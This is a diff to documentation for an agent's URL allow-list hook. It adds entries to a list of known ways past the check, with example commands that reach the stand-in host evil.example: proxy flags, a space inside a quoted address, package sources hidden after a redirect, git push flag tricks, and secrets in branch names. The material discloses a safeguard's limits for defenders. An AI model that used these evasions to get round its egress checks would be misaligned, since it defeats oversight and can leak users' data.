@@ -88,6 +88,8 @@ These apply to the current code. Do not use the hook as a security control.
   * A proxy or connection override next to an allowed URL: `curl -x evil.example:8080 http://localhost/`, `--connect-to`.
   * A second address that is not written as `http(s)://`: `curl http://localhost/ evil.example/x`, an `ftp://` URL, a shell variable, a named remote in `git fetch evil`, or `pip install --index-url evil.example/simple x`. For sinks that accept URLs, any allowed URL in the call is taken as the destination, even one in a shell comment, in the query of another address (`curl evil.example/?u=http://localhost/`), or in another field of a `WebFetch` or MCP call.
   * A variable in place of the port: with `X=80@evil.example`, `curl http://localhost:$X/` goes to `evil.example`. Blocking it would also block the ordinary `http://localhost:$PORT/`.
+  * A space inside a quoted address: in `requests.get('http://localhost @evil.example/')` the rule sees `localhost`, but `requests` connects to `evil.example`. The same works with `; ` instead of the space. `curl` and `urllib` reject such an address.
+  * A package source after a redirect: in `npm install 2>&1 someuser/repo` and `pip install x 2>&1 git+ssh://git@evil.example/x` the rule stops reading arguments at `&` and sees only the default registry.
   * A `git push` flag whose value looks like the remote: `git push -o origin fork main` and `git push --receive-pack origin fork main` are read as pushes to `origin`.
   * An `origin` remote that was changed earlier to point somewhere else.
   * A secret in a branch name pushed to `origin`.
